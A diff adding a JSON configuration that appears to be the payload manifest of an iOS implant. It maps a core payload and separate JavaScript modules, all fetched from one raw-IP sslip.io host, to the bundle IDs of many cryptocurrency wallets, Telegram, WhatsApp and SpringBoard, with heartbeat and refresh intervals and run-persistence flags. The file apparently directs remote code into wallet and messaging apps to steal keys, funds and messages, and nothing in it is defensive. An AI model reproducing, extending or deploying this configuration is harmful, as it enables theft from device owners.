@@ -1,0 +1,235 @@
+{
+  "settings": {
+    "configRefreshInterval": 600,
+    "heartbeatReportInterval": 600,
+    "minPingIntervalPerDomain": 30,
+    "validationCacheTTL": 300
+  },
+  "core": {
+    "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/corepayload.js",
+    "sha256": "8b32edde7135fe89130bc742fd2ff723d464506192095a916c1ad13f2a8a661b",
+    "size": 2373784
+  },
+  "entries": [
+    {
+      "bundleId": "io.metamask.MetaMask",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/a1lib.js",
+      "sha256": "612cb971bd84f005bc10ac701293b0f80ebafd25b51e7ba6d541df2d536f5e69",
+      "size": 270328,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "im.token.app",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/b2lib.js",
+      "sha256": "1e86532642e13027cf77f32e50ee1314e2bf35015c4556085fc2eba7e6b8d6d8",
+      "size": 303216,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.tronlink.hdwallet",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/c3lib.js",
+      "sha256": "e7b06484763ee379c969613fbfe73bab29f1a0836ae2208136df564596354a04",
+      "size": 270080,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.sixdays.trust",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/d4lib.js",
+      "sha256": "b0b6c50df15e1e99c4d23da002b29f31a648a7bab9831283d6306cc7a60bdd42",
+      "size": 6723936,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "org.toshi.distribution",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/e5lib.js",
+      "sha256": "b541840d71f466c249422012fc0e91f0c90a35c9759bb791e721567cdb773cb1",
+      "size": 236912,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.bitkeep.os",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/f6lib.js",
+      "sha256": "4c2d67afd451badc642db9ee188972217718c399ac999a83e20e4501229d22d3",
+      "size": 237368,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.jbig.tonkeeper",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/g7lib.js",
+      "sha256": "3550126071fb4dac0b39b35b5673274ec54fca60c989be8ccc7653db290b395b",
+      "size": 305144,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.uniswap.mobile",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/h8lib.js",
+      "sha256": "6d8cfa2a73f5ef754e2ae5ba83b7b4f0588cbe1bb1d2970bf89bfaba954c9ff4",
+      "size": 236568,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.apple.springboard",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/helion.js",
+      "sha256": "73390742eba6f7a85d894f961efa77272fbaceb91a278efcad4f497612c02699",
+      "size": 211856,
+      "cold": 0,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "app.phantom",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/i9lib.js",
+      "sha256": "cf2d1788cb336581dfbdd556eb77f983fca4b0d39250efbfe4f10b20214576e5",
+      "size": 302408,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "org.mytonwallet.app",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/j10lib.js",
+      "sha256": "2b90b95338f4f928eaccbaa6bbd6a5283def5ec9bf97e2902c4d2a3f7e502649",
+      "size": 2390680,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "exodus-movement.exodus",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/k11lib.js",
+      "sha256": "0035f50f9adb9ba98ef1eb394724c3ff6cf7a4a26dc6e7662a1c9c95afa20ed1",
+      "size": 301992,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.skymavis.Genesis",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/l12lib.js",
+      "sha256": "7979c79f58b7316557cba7d0f49fac2c409010aa770fab74348e6d974d1ea244",
+      "size": 235952,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.kyrd.krystal.ios",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/m13lib.js",
+      "sha256": "6715b1be1c0b35fe82cce71eb224db32205df9bb53e55083d592b711f16d008f",
+      "size": 455272,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.tonhub.app",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/n14lib.js",
+      "sha256": "2daa9dc9cedda40b2b0793bdc38314e8f2e694ebf10f27bf2fb45030af9b538a",
+      "size": 335912,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.global.wallet.ios",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/p16lib.js",
+      "sha256": "d46c0d304370b4ca40526d029bce48e9912d8b5111cb6f4db359c769a951e8bb",
+      "size": 235584,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "coin98.crypto.finance.insights",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/q17lib.js",
+      "sha256": "0d0e89b9a48c2471b00b2c47d81fc17b3b4a3c74414127a009b3f0658801181d",
+      "size": 252976,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.bitpie.wallet",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/r18lib.js",
+      "sha256": "86dc5728538e67197d71f731c640652ebfb0b03b9da15d5ba78cbfa0aa9d8c4f",
+      "size": 302344,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.solflare.mobile",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/s19lib.js",
+      "sha256": "9cfcdc594e2d5c4d4eefe4e5a967d90096eedfd352c89c87ed81c716aca25966",
+      "size": 271288,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "com.okex.OKExAppstoreFull",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/t20lib.js",
+      "sha256": "80a056f8e12be600bb3c2b72fa90189d3aff4ac9798aa3ca10e266d34b84e5ba",
+      "size": 2339408,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "ph.telegra.Telegraph",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/tglib.js",
+      "sha256": "f78879169b1322d39a8f86a0f27a049b4900b213f2a836124ab6f8900a2fbd9e",
+      "size": 362064,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    },
+    {
+      "bundleId": "net.whatsapp.WhatsApp",
+      "url": "https://nw7f3.134-122-191-134.sslip.io/channel/L.A.OJ/details/wap.js",
+      "sha256": "09e0ab1dde2183393bfc291006cf03495250e8117557a6d953dfa8a6e082d36c",
+      "size": 384208,
+      "cold": 1,
+      "flags": {
+        "do_not_close_after_run": true
+      }
+    }
+  ]
+}
